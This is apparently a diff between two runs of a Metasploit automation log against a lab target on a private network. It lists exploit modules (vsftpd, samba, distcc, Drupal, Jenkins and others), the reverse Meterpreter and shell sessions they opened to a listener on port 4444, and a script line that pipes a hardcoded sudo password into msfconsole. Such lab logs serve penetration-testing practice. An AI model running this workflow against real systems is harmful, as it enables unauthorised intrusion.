@@ -2,40 +2,32 @@ Warning: Permanently added '[127.0.0.1]:2222' (ED25519) to the list of known hos
 rc=0
 === 2.ssh_login ===
 msf_rc=0 (ssh_login)
-[*] SSH session 1 opened (192.168.175.131:43017 -> 192.168.175.135:22) at 2026-12-26 05:22:49 -0500
+[*] SSH session 1 opened (192.168.175.131:36789 -> 192.168.175.135:22) at 2026-12-26 16:15:16 -0500
 [*] Auxiliary module execution completed
 
-=== 2.vsftpd ===
-msf_rc=0 (vsftpd)
-[*] Meterpreter session 1 opened (192.168.175.131:4444 -> 192.168.175.135:47659) at 2026-12-26 05:23:07 -0500
-
-=== 2.samba ===
-/tmp/part2-modules.sh: line 96:  2269 Done                       echo kali
-      2270 Killed                     | sudo -S timeout -k 15 120 msfconsole -q -n -r "$D/$m.rc" < /dev/null > "$D/$m.log" 2>&1
-msf_rc=137 (samba)
-[*] Command shell session 1 opened (192.168.175.131:4444 -> 192.168.175.135:47660) at 2026-12-26 05:23:28 -0500
+=== 2.drupal ===
+msf_rc=0 (drupal)
+[*] Meterpreter session 1 opened (192.168.175.131:4444 -> 192.168.175.135:58568) at 2026-12-26 16:15:36 -0500
 
 === 2.unreal ===
-/tmp/part2-modules.sh: line 96:  2324 Done                       echo kali
-      2325 Killed                     | sudo -S timeout -k 15 120 msfconsole -q -n -r "$D/$m.rc" < /dev/null > "$D/$m.log" 2>&1
-msf_rc=137 (unreal)
-[*] Command shell session 1 opened (192.168.175.131:4444 -> 192.168.175.135:47662) at 2026-12-26 05:26:01 -0500
+msf_rc=0 (unreal)
+[*] Exploit completed, but no session was created.
 
-=== 2.distcc ===
-/tmp/part2-modules.sh: line 96:  2376 Done                       echo kali
-      2377 Killed                     | sudo -S timeout -k 15 120 msfconsole -q -n -r "$D/$m.rc" < /dev/null > "$D/$m.log" 2>&1
-msf_rc=137 (distcc)
-[*] Command shell session 1 opened (192.168.175.131:4444 -> 192.168.175.135:49940) at 2026-12-26 05:27:58 -0500
+=== 2.elastic ===
+msf_rc=0 (elastic)
+[-] Exploit failed: cmd/unix/reverse is not a compatible payload.
+[*] Exploit completed, but no session was created.
 
-=== 2.java_rmi ===
-msf_rc=0 (java_rmi)
-[*] Meterpreter session 1 opened (192.168.175.131:4444 -> 192.168.175.135:50924) at 2026-12-26 05:30:07 -0500
+=== 2.jenkins ===
+msf_rc=0 (jenkins)
+[-] Exploit failed: cmd/unix/reverse is not a compatible payload.
+[*] Exploit completed, but no session was created.
+
+=== 2.proftpd ===
+msf_rc=0 (proftpd)
+[*] Exploit completed, but no session was created.
 
 === all sessions across the six consoles ===
-[*] Command shell session 1 opened (192.168.175.131:4444 -> 192.168.175.135:49940) at 2026-12-26 05:27:58 -0500
-[*] Meterpreter session 1 opened (192.168.175.131:4444 -> 192.168.175.135:50924) at 2026-12-26 05:30:07 -0500
-[*] Command shell session 1 opened (192.168.175.131:4444 -> 192.168.175.135:47660) at 2026-12-26 05:23:28 -0500
-[*] SSH session 1 opened (192.168.175.131:43017 -> 192.168.175.135:22) at 2026-12-26 05:22:49 -0500
-[*] Command shell session 1 opened (192.168.175.131:4444 -> 192.168.175.135:47662) at 2026-12-26 05:26:01 -0500
-[*] Meterpreter session 1 opened (192.168.175.131:4444 -> 192.168.175.135:47659) at 2026-12-26 05:23:07 -0500
+[*] Meterpreter session 1 opened (192.168.175.131:4444 -> 192.168.175.135:58568) at 2026-12-26 16:15:36 -0500
+[*] SSH session 1 opened (192.168.175.131:36789 -> 192.168.175.135:22) at 2026-12-26 16:15:16 -0500
 === END PART 2 ===
